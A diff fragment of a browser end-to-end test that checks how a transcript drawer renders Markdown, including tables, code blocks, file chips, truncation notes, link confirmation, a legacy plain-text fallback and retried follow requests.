+          expandLabels: Array.from(list.querySelectorAll(".md-expand-btn")).map((b) => b.textContent ?? ""),
+          userHasHeading: Boolean(userRow?.querySelector(".md-h")),
+          userText: userRow?.querySelector(".tx-body")?.textContent ?? "",
+          followParams: window.__txFollowParams,
+        };
+      })()`);
+      assert.equal(mdAudit.followParams[0]?.["line_breaks"], true);
+      assert.equal(mdAudit.anchorCount, 0);
+      assert.equal(mdAudit.imgCount, 0, "images must never render as <img>");
+      assert.equal(mdAudit.headingCount, 2);
+      assert.equal(mdAudit.tableCount, 1);
+      assert.equal(mdAudit.codeWrapCount, 2);
+      assert.equal(
+        mdAudit.codeCopyCount,
+        1,
+        "only the clean code block offers Copy; unseen-char code block must not",
+      );
+      assert.deepEqual(mdAudit.fileChips, [
+        "/Users/admin/repo/packages/local/src/ui/page/seat-drawer.js#L120",
+        "conversation://6239de4f-5950-4b6d-982b-d2a66e92ed25",
+      ]);
+      assert.deepEqual(mdAudit.extLinks, ["Batolin Release Guide (docs.example.com)"]);
+      assert.equal(mdAudit.truncNotes.length, 1);
+      assert.match(mdAudit.truncNotes[0] ?? "", /cut off before it reached the page/);
+      assert.ok(
+        mdAudit.expandLabels.some(
+          (l) => l.includes("rest cut off") && !l.toLowerCase().includes("full reply"),
+        ),
+        `truncated fold button must not call it full reply: ${JSON.stringify(mdAudit.expandLabels)}`,
+      );
+      assert.equal(mdAudit.userHasHeading, false);
+      assert.ok(mdAudit.userText.includes("## Keep user prompt plain\nSecond line"));
+
+      // Capture 2x Retina screenshots of Markdown transcript + truncated note + expanded reply
+      await cdp.eval('document.getElementById("drawer-tx-list").scrollTop = 0');
+      await new Promise((r) => setTimeout(r, 120));
+      await cdp.screenshot("pr1093-markdown-top");
+      await cdp.eval(
+        'document.getElementById("drawer-tx-list").scrollTop = document.getElementById("drawer-tx-list").scrollHeight',
+      );
+      await new Promise((r) => setTimeout(r, 120));
+      await cdp.screenshot("pr1093-markdown-bottom");
+
+      // External https link still routes through 0048 confirmation sheet
+      await cdp.click("#drawer-tx-list .md-ext-link");
+      await cdp.waitFor('!document.getElementById("link-confirm-sheet").hidden');
+      await cdp.eval(
+        'window.dispatchEvent(new KeyboardEvent("keydown", { key: "Escape", bubbles: true }))',
+      );
+      await cdp.waitFor('document.getElementById("link-confirm-sheet").hidden');
+
+      // 2. Older local process (result: null) degrades cleanly to plain text
+      await cdp.click("#drawer-close");
+      await cdp.waitFor('document.getElementById("seat-drawer").hidden');
+      await cdp.eval('window.__txMode = "legacy"; window.__txFollowParams = [];');
+      await cdp.clickReal('#territory-graph [data-seat="copy"]');
+      await cdp.waitFor(
+        '!document.getElementById("seat-drawer").hidden && document.querySelector("#drawer-tx-list .plain-text") !== null',
+      );
+      const legacyAudit = await cdp.eval<{ headings: number; tables: number; plain: number }>(
+        `({
+          headings: document.querySelectorAll("#drawer-tx-list .md-h").length,
+          tables: document.querySelectorAll("#drawer-tx-list table.md-table").length,
+          plain: document.querySelectorAll("#drawer-tx-list .plain-text").length,
+        })`,
+      );
+      assert.equal(legacyAudit.headings, 0);
+      assert.equal(legacyAudit.tables, 0);
+      assert.ok(legacyAudit.plain >= 2);
+
+      // 3. Repeated `lost` before `synced`: opens once more with line_breaks, then without line_breaks
+      await cdp.click("#drawer-close");
+      await cdp.waitFor('document.getElementById("seat-drawer").hidden');
+      await cdp.eval('window.__txMode = "lost_twice"; window.__txFollowParams = [];');
+      await cdp.clickReal('#territory-graph [data-seat="copy"]');
+      await cdp.waitFor(
+        'window.__txFollowParams.length >= 3 && document.querySelector("#drawer-tx-list .plain-text") !== null',
+        8000,
+      );
+      const lostParams = await cdp.eval<Record<string, unknown>[]>("window.__txFollowParams");
+      assert.equal(lostParams[0]?.["line_breaks"], true);
+      assert.equal(lostParams[1]?.["line_breaks"], true);
+      assert.equal("line_breaks" in (lostParams[2] ?? {}), false);
+      assert.equal(
+        await cdp.eval<number>('document.querySelectorAll("#drawer-tx-list .md-h").length'),
+        0,
+      );
 
       assert.deepEqual(cdp.pageErrors, [], `Page errors: ${cdp.pageErrors.join("; ")}`);
       assert.deepEqual(cdp.consoleErrors, [], `Console errors: ${cdp.consoleErrors.join("; ")}`);
